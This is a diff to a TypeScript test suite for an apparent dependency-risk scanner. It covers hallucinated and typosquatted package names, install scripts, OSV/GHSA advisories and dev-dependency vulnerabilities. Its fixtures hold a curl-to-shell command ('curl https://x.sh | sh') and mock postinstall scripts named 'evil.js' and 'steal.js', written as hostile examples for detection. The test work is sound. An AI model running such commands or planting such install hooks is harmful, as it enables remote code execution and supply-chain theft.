@@ -1,6 +1,6 @@
 import { test } from "node:test";
 import assert from "node:assert/strict";
-import { baseVersion, enrichDependencies } from "./dependency-intel.js";
+import { baseVersion, enrichDependencies, isNoOpScript } from "./dependency-intel.js";
 import type { DependencyResult } from "./types.js";
 
 const now = new Date("2026-11-02T12:00:00Z");
@@ -69,16 +69,15 @@ test("OSV advisories carry their CVE aliases and whether a fix exists (Vulnerabi
   assert.equal(out[0]!.fixAvailable, true);
 });
 
-test("non-existent package is a warning, not proof of maliciousness", async () => {
+test("non-existent package (hallucinated name) is high: a human checks it", async () => {
   const out = await enrichDependencies(
     [dep("react-super-auth-helperz")],
     fakeFetch({ querybatch: () => json({ results: [{}] }) }),
     now,
   );
   assert.equal(out[0]!.riskLevel, "high");
-  assert.equal(out[0]!.trustScore, 40);
-  assert.match(out[0]!.reason!, /introuvable/);
-  assert.match(out[0]!.reason!, /ne prouve pas/);
+  assert.equal(out[0]!.trustScore, 0);
+  assert.match(out[0]!.reason!, /n'existe pas/);
 });
 
 test("brand-new, unpopular package with install script ⇒ medium + low trust", async () => {
@@ -102,6 +101,32 @@ test("brand-new, unpopular package with install script ⇒ medium + low trust", 
   assert.match(out[0]!.reason!, /postinstall/);
 });
 
+test("a no-op install script is not a risk; the installed version is the one checked", async () => {
+  assert.ok(isNoOpScript("echo 'preinstall: no-op'"));
+  assert.ok(isNoOpScript("true") && isNoOpScript("exit 0") && isNoOpScript("echo ok && exit 0"));
+  assert.ok(!isNoOpScript("node x.js") && !isNoOpScript("echo hi && curl https://x.sh | sh"));
+  const out = await enrichDependencies(
+    [{ ...dep("young-sdk"), version: "^2.0.0", resolvedVersion: "2.1.0" }],
+    fakeFetch({
+      querybatch: () => json({ results: [{}] }),
+      "registry.npmjs.org/young-sdk": () =>
+        json({
+          time: { created: "2026-01-01T00:00:00Z" },
+          maintainers: [{}, {}],
+          "dist-tags": { latest: "3.0.0" },
+          versions: {
+            "2.1.0": { scripts: { preinstall: "echo 'preinstall: no-op'" } },
+            "3.0.0": { scripts: { postinstall: "node evil.js" } },
+          },
+        }),
+      "last-week/young-sdk": () => json({ downloads: 2_000_000 }),
+    }),
+    now,
+  );
+  assert.equal(out[0]!.riskLevel, "low");
+  assert.doesNotMatch(out[0]!.reason ?? "", /installation/);
+});
+
 test("network failure leaves the deterministic result unchanged", async () => {
   const boom = (async () => {
     throw new Error("offline");
@@ -110,7 +135,7 @@ test("network failure leaves the deterministic result unchanged", async () => {
   assert.deepEqual(await enrichDependencies(input, boom, now), input);
 });
 
-test("PyPI and Go packages absent from registries are warnings", async () => {
+test("PyPI: non-existent package is high; Go: missing module too", async () => {
   const out = await enrichDependencies(
     [
       { ecosystem: "PyPI", name: "fastapi-securitee-helper", version: "*", trustScore: 80, riskLevel: "low" },
@@ -154,4 +179,41 @@ test("established package: single maintainer / native install step are not risks
   );
   assert.equal(out[0]!.riskLevel, "low");
   assert.equal(out[0]!.trustScore, 80);
+});
+
+test("several critical signals together: an imitation that runs code at install ⇒ critical", async () => {
+  const squat: DependencyResult = { ...dep("lodahs"), riskLevel: "high", typosquatOf: "lodash" };
+  const routes = (installScript: boolean) =>
+    fakeFetch({
+      querybatch: () => json({ results: [{}] }),
+      "registry.npmjs.org/lodahs": () =>
+        json({
+          time: { created: "2020-01-01T00:00:00Z" },
+          maintainers: [{}, {}],
+          "dist-tags": { latest: "1.0.0" },
+          versions: { "1.0.0": { scripts: installScript ? { postinstall: "node steal.js" } : {} } },
+        }),
+      "last-week/lodahs": () => json({ downloads: 5_000 }),
+    });
+  const alone = await enrichDependencies([squat], routes(false), now);
+  assert.equal(alone[0]!.riskLevel, "high", "the name alone never blocks");
+  const together = await enrichDependencies([squat], routes(true), now);
+  assert.equal(together[0]!.riskLevel, "critical");
+  assert.match(together[0]!.reason!, /Plusieurs signaux critiques/);
+});
+
+test("a development dependency's known vulnerability is not a production risk", async () => {
+  const out = await enrichDependencies(
+    [{ ...dep("lodash", "^4.17.10"), dev: true }],
+    fakeFetch({
+      querybatch: () => json({ results: [{ vulns: [{ id: "GHSA-p6mc-m468-83gw" }] }] }),
+      "vulns/GHSA": () => json({ id: "GHSA-p6mc-m468-83gw", database_specific: { severity: "CRITICAL" } }),
+      "registry.npmjs.org/lodash": () =>
+        json({ time: { created: "2012-04-23T00:00:00Z" }, maintainers: [{}, {}], license: "MIT" }),
+      "last-week/lodash": () => json({ downloads: 50_000_000 }),
+    }),
+    now,
+  );
+  assert.equal(out[0]!.riskLevel, "medium");
+  assert.match(out[0]!.reason!, /GHSA-p6mc-m468-83gw/);
 });
